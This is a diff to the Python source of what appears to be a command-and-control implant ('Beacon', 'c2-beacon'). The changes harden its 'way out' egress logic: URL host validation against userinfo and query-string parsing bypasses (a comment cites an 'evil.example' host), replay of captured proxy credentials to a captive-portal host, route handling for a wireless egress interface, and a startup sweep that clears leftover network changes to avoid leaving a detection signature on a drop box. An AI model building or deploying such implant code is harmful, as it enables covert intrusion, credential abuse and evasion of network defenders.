@@ -2326,8 +2326,41 @@ def _way_out_on_this_network(host) -> bool:
     """
     if not isinstance(host, str) or not host.strip():
         return False
+    # **An authority with userinfo in it is refused**, not parsed:
+    # `10.0.0.1@8.8.8.8` has a host of `8.8.8.8` and this read it as
+    # `10.0.0.1` -- measured, the resolver and this disagreed about which
+    # half of the string was the host, and the half this one read was
+    # the half an attacker chose to make it say yes.
+    # `_way_out_is_loopback` has stripped userinfo since it was written;
+    # the newer guard on the same question did not. Refused rather than
+    # stripped because no captive portal redirect carries a userinfo and
+    # no proxy is named with one: the form exists here only to disguise
+    # a host, so its presence is the answer.
+    if "@" in host:
+        return False
     name = host.split(":", 1)[0].strip().lower().rstrip(".")
+    # And then **only the characters a host can be made of**, which is a
+    # whitelist because every round of blacklisting here has missed one:
+    # an authority ends at `?` and `#` as well as at `/`, so
+    # `http://8.8.8.8?x=/y` left `8.8.8.8?x=` for this to read -- not a
+    # dotted quad, so "a name", so allowed -- while `urlsplit` and
+    # urllib both resolve 8.8.8.8. Measured. The `@` test above stays
+    # because it reads the whole string: userinfo hides behind the port
+    # split, where `10.0.0.1:8080@evil.example` leaves `10.0.0.1`.
     if not name or name.startswith("["):
+        return False
+    if set(name) - set("abcdefghijklmnopqrstuvwxyz0123456789-._"):
+        return False
+    # Loopback **by name** as well as by number, and before the "a name,
+    # not an address" answer below -- which is where this guard was
+    # first put, so it could never be reached. `_way_out_is_loopback` in
+    # `beacon.py` has counted `localhost` as loopback since it was
+    # written; this file refused `127.0.0.1` and took `localhost`, and
+    # the one listener this design restricts to loopback is the model's,
+    # so a planted portal POSTed an attacker's body to it -- measured
+    # end to end.
+    if name in ("localhost", "localhost.localdomain", "ip6-localhost",
+                "ip6-loopback", "loopback"):
         return False
     parts = name.split(".")
     numeric = all(part and not (set(part) - set("0123456789"))
@@ -11002,6 +11035,15 @@ class Beacon:
         own threat model says a local attacker may win. A planted borrow
         file bought one arbitrary POST, with an arbitrary body, to any
         host it named.
+
+        **The host is read with `urlsplit`**, which is the reader urllib
+        itself uses, because slicing the authority off at the first `/`
+        asked about a different string than the one the request would go
+        to: an authority ends at `?` and `#` as well, so
+        `http://8.8.8.8?x=/y` left `8.8.8.8?x=` for the guard to read --
+        not a dotted quad, so "a name", so allowed -- while the POST
+        went to 8.8.8.8. Measured. Userinfo is refused outright rather
+        than parsed: no captive portal redirect carries one.
         """
         portal = borrow.get("portal")
         if not isinstance(portal, dict):
@@ -11010,7 +11052,16 @@ class Beacon:
         if (not isinstance(url, str) or not url.startswith("http://")
                 or not isinstance(portal.get("body"), str)):
             return None
-        if not _way_out_on_this_network(url[len("http://"):].split("/")[0]):
+        try:
+            parsed = urllib.parse.urlsplit(url)
+            host, userinfo = parsed.hostname, parsed.username
+        except ValueError:
+            # A malformed IPv6 authority. urllib would refuse it too, but
+            # after this verb had decided it was replayable.
+            return None
+        if userinfo is not None or not host:
+            return None
+        if not _way_out_on_this_network(host):
             return None
         return portal
 
@@ -11047,7 +11098,8 @@ class Beacon:
             return ("[error] Not borrowing a credential: the scout has "
                     "captured %d, none of them usable%s. One is usable when "
                     "it carries all four of a kind, an account, a password "
-                    "and the proxy it was sent to%s. Nothing was changed."
+                    "and the proxy it was sent to, and that proxy is on "
+                    "this network%s. Nothing was changed."
                     % (len(entries),
                        " (" + ", ".join(kinds) + ")" if kinds else "",
                        "; a proxy-NTLM or proxy-Negotiate header is a "
@@ -11387,7 +11439,14 @@ class Beacon:
         # `nac_bypass` keeps the same ledger for the main table's default
         # and for the same reason.
         installing = "default via %s dev %s" % (router, iface)
-        self._radio_displaced = self._radio_table_route(installing)
+        # **Kept across a repeat**, which this file calls the ordinary
+        # case two screens up: the second attempt finds only this rung's
+        # own route, reads back nothing -- correctly -- and the nothing
+        # then *overwrote* the operator's route from the first attempt.
+        # Every later rollback restored nothing and said every step had
+        # been undone. Measured.
+        displaced, already = self._radio_table_route(installing)
+        self._radio_displaced = displaced or self._radio_displaced
         failure = step(["ip", "route", "replace"] + installing.split()
                        + ["table", self._RADIO_TABLE])
         if failure:
@@ -11402,7 +11461,19 @@ class Beacon:
         # record of it anywhere. The kernel refuses a `del` whose
         # gateway does not match, measured, so the exact form is both
         # safe and idempotent.
-        self._radio_route = installing
+        # **And only when this rung put it there.** `already` is the
+        # table holding exactly this route before the install, which has
+        # two causes: a repeat of this rung -- the ordinary case, where
+        # the route is the previous attempt's and is this rung's to take
+        # back -- or an operator who happens to hold the same words, who
+        # had it deleted by name on the way out by a rollback whose
+        # sentence says it undid only its own steps. `_radio_route` is
+        # what tells the two apart, and after a crash of this process it
+        # is empty: the route is then left rather than taken, because
+        # leaving one of this rung's is the smaller harm, and the sweep
+        # at startup is what cleans that up.
+        self._radio_route = ("" if already and self._radio_route != installing
+                             else installing)
         # `ip rule` has no `replace` and stacks silently, so the rule is
         # removed before it is added. A delete of a rule that is not there
         # is a non-zero exit and nothing else.
@@ -12031,12 +12102,18 @@ class Beacon:
         route made the rollback either put the rung's route back after
         saying it was gone, or warn that a route it had deleted itself
         was "displaced" and lost.
+
+        The answer is `(displaced, already)`: `already` says the table
+        held exactly the route about to be installed, which is the one
+        state in which the rollback must **not** delete it by name --
+        the route is then an operator's, and this rung only re-wrote it
+        with the same words.
         """
         code, output = self._radio_run(
             ["ip", "route", "show", "table", self._RADIO_TABLE],
             timeout=self._RADIO_TIMEOUT)
         if code != 0:
-            return ""
+            return "", False
         entries = []                # type: List[str]
         for line in output.splitlines():
             spec = line.strip()
@@ -12048,32 +12125,23 @@ class Beacon:
                 entries.append(spec)
         for spec in entries:
             parts = spec.split()
-            if parts[:1] != ["default"] or "proto" in parts and "kernel" in (
-                    parts[parts.index("proto") + 1:parts.index("proto") + 2]):
+            if parts[:1] != ["default"]:
                 continue
             # A different metric is a different key, so the install does
             # not touch it.
             if "metric" in parts:
                 continue
-            kept = []
-            index = 0
-            while index < len(parts):
-                token = parts[index]
-                if token in ("linkdown", "dead"):
-                    index += 1
-                    continue
-                if (token == "expires" and index + 1 < len(parts)
-                        and parts[index + 1].endswith("sec")):
-                    seconds = parts[index + 1][:-3]
-                    kept.extend([token,
-                                 "1" if seconds in ("", "0") else seconds])
-                    index += 2
-                    continue
-                kept.append(token)
-                index += 1
-            spec = " ".join(kept)
-            return "" if spec == installing else spec
-        return ""
+            # The status words `ip` prints and `replace` refuses:
+            # measured, a carrier-down radio prints `linkdown` and the
+            # whole spec is then refused. `expires NNNsec` is **not**
+            # here, because `ip route show table <n>` does not print it
+            # for a FIB route -- measured as well, after a round took
+            # the IPv6 ruling from `nac_bypass` and applied it to a
+            # reader that cannot see that token.
+            spec = " ".join(word for word in parts
+                            if word not in ("linkdown", "dead"))
+            return ("", True) if spec == installing else (spec, False)
+        return "", False
 
     def _radio_rule(self, verb: str, address: str) -> List[str]:
         """`ip rule <verb>` for one of this rung's own source rules.
@@ -12160,7 +12228,25 @@ class Beacon:
         kernel reports none for answers `None`, and the rollback removes
         its rule without deleting an address at a length nobody said.
         """
-        rules = []                  # type: List[str]
+        rules = self._radio_marked()
+        if rules is None:
+            return None
+        if not rules:
+            return []
+        prefixes = self._radio_addresses(iface) or {}
+        return [(address, prefixes.get(address)) for address in rules]
+
+    def _radio_marked(self) -> Optional[List[str]]:
+        """The addresses this rung's own rule names, per the kernel.
+
+        The half of `_radio_installed` that needs no interface, because
+        a source rule at this rung's priority in this rung's table is
+        the mark this rung leaves and it names an *address*. The startup
+        sweep reads it before it knows -- or can find out -- which
+        device that address is on. `None` for "could not be asked",
+        which is the distinction the whole rollback rests on.
+        """
+        found = []                  # type: List[str]
         code, output = self._radio_run(
             ["ip", "rule", "show", "table", self._RADIO_TABLE,
              "pref", self._RADIO_RULE_PREF], timeout=self._RADIO_TIMEOUT)
@@ -12171,12 +12257,9 @@ class Beacon:
             if "not" in parts or "from" not in parts:
                 continue
             candidate = parts[parts.index("from") + 1]
-            if _is_ipv4(candidate) and candidate not in rules:
-                rules.append(candidate)
-        if not rules:
-            return []
-        prefixes = self._radio_addresses(iface) or {}
-        return [(address, prefixes.get(address)) for address in rules]
+            if _is_ipv4(candidate) and candidate not in found:
+                found.append(candidate)
+        return found
 
     # ── Rung 4: take an identity, which this repository already does ──
 
@@ -13089,12 +13172,14 @@ class Beacon:
         if not self._way_out_state_dir:
             return None
         path = self._way_out_path(name)
-        if not self._way_out_ours(path):
+        verdict = self._way_out_ours(path)
+        if verdict is False:
             logger.warning(
                 "way out: %s is not owned by this process (uid %d) or its "
                 "directory is writable by somebody else, so it is not read: "
                 "that file chooses what this implant does next",
                 path, os.geteuid())
+        if not verdict:
             return None
         try:
             with open(self._way_out_path(name), "rb") as handle:
@@ -13106,16 +13191,26 @@ class Beacon:
         return loaded
 
     @staticmethod
-    def _way_out_ours(path: str) -> bool:
+    def _way_out_ours(path: str) -> Optional[bool]:
         """Whether `path` and its directory are this process's own.
 
         A copy of `handoff.ours`, which is a copy of
         `trigger.IdentityTrigger._ours`: owned by this euid, not
         writable by group or other, on the file and on the directory
         holding it, and not a symlink.
+
+        **`None` for a file that is not there**, which is the ordinary
+        state of most of these: a reader that treated absent as refused
+        logged a false sentence on every cycle and buried the one that
+        would have been true.
         """
         try:
             found = os.lstat(path)
+        except FileNotFoundError:
+            return None
+        except OSError:
+            return False
+        try:
             holder = os.lstat(os.path.dirname(path) or ".")
         except OSError:
             return False
@@ -14938,10 +15033,109 @@ class Beacon:
     def start(self):
         self._running = True
         self._init_proxy()
+        self._way_out_sweep_radio()
         self._thread = threading.Thread(
             target=self._beacon_loop, daemon=True, name="c2-beacon",
         )
         self._thread.start()
+
+    def _way_out_sweep_radio(self) -> None:
+        """Roll back a radio rung an earlier run of this process left up.
+
+        `Beacon.stop()` rolls the rung back because what makes it useful
+        -- a socket bind -- dies with the process. A process that is
+        **killed** never reaches that: `raccoon-beacon.service` is
+        `Restart=always`, and a SIGKILL after `TimeoutStopSec`, an OOM
+        kill or a power cut on a drop box leaves the association, the
+        lease, a renewing `dhclient`, the address, the source rule and
+        the scoped route behind -- measured -- with the next process
+        holding no bind, so `stop()` sees nothing to undo and the radio
+        stays up for the life of the deployment. That is the detection
+        signature this feature's own page spends a paragraph on, and
+        the page's claim that stopping the beacon rolls the rung back.
+
+        The kernel is the record, which is this rung's own ruling about
+        every other question of what it installed: a source rule at its
+        own priority in its own table, and no bind in this process to
+        make it mean anything. The lease supplies the router, so the
+        route can be named rather than guessed.
+
+        Raises nothing, and runs only on a build with the way out on.
+
+        **The kernel's mark is read first, and the interface second.**
+        Asking `_radio_iface()` first made the whole sweep depend on a
+        reader that answers "no wireless interface on this host" for
+        reasons that have nothing to do with the residue -- a radio
+        whose driver did not come back after the power cut that killed
+        the process, a USB adapter this method's policy refuses -- and
+        those are the same events. Measured on a real kernel: with the
+        rule, the address and the lease all present, an interface that
+        did not look like a radio made the sweep return in silence. The
+        rule is the mark, the rule names the address, and the address
+        names the device.
+
+        **The interface is left up.** Whether the dead process raised it
+        is not written anywhere, and downing one an operator raised is
+        the harm two earlier rounds of this rung were about -- so the
+        sweep drops the association, the lease, the client, the address
+        and the rule, and leaves `IFF_UP` as it found it. The rollback's
+        own sentence says so, and it goes on the trail.
+        """
+        if not self._way_out_enabled:
+            return
+        marked = self._radio_marked()
+        if not marked:
+            return
+        iface = self._radio_iface()[0] or self._radio_device_of(marked)
+        installed = self._radio_installed(iface) if iface else None
+        if iface and not installed:
+            return
+        _leased, _prefix, router = _radio_lease(
+            self._way_out_path(_WAY_OUT_RADIO_LEASE_NAME))
+        if router and iface:
+            self._radio_route = "default via %s dev %s" % (router, iface)
+        logger.warning(
+            "way out: an earlier run of this process left the radio rung up "
+            "on %s (%s), and nothing in this one is bound to it -- rolling "
+            "it back", iface or "an interface it cannot name",
+            ", ".join(marked))
+        answer, rolled = self._radio_rollback_report(
+            iface or "", None, "an earlier run of this beacon left it up")
+        if not rolled:
+            # Said in full rather than summarised, because this is the
+            # one teardown nobody watched the other half of: an address
+            # whose lease is released and which is still on the radio is
+            # a duplicate address on an open network, and the sentence
+            # names it.
+            logger.warning("way out: the sweep did not finish: %s", answer)
+        # On the trail too, and this is the line that matters most of
+        # the three: nobody watched the process that left this behind.
+        # A trail read after a deployment otherwise shows a radio rung
+        # taken up with no line saying it ever came down, and no hint
+        # that the thing which took it down was a *restart*.
+        self._way_out_append_trail({
+            "event": "sweep",
+            "verb": "radio",
+            "why": "an earlier run of this beacon left it up",
+            "found": list(marked),
+            "rolled": rolled,
+            "at": time.time(),
+        })
+
+    def _radio_device_of(self, addresses: List[str]) -> str:
+        """The device holding one of `addresses`, or "". Raises nothing."""
+        code, output = self._radio_run(["ip", "-o", "addr", "show"],
+                                       timeout=self._RADIO_TIMEOUT)
+        if code != 0:
+            return ""
+        for line in output.splitlines():
+            parts = line.split()
+            if len(parts) < 4 or "inet" not in parts:
+                continue
+            shown = parts[parts.index("inet") + 1]
+            if shown.partition("/")[0] in addresses:
+                return parts[1].rstrip(":")
+        return ""
 
     def stop(self):
         self._running = False
@@ -14989,4 +15183,18 @@ class Beacon:
             # runs nothing.
             self._radio_rollback(iface or "", self._way_out_source,
                                  "the beacon is stopping")
+            # **And onto the trail**, because the trail is the only
+            # record that outlives this process and this is a change to
+            # the device: every *attempt* writes a line, and the
+            # teardown that undoes one wrote none, so a trail read after
+            # a deployment said the rung had been taken up and never
+            # said it came down. `_way_out_append_trail` and not
+            # `_way_out_record_attempt`: a teardown is not an attempt
+            # and must not touch the window's `spent`.
+            self._way_out_append_trail({
+                "event": "rollback",
+                "verb": "radio",
+                "why": "the beacon is stopping",
+                "at": time.time(),
+            })
         logger.info("Beacon stopped")
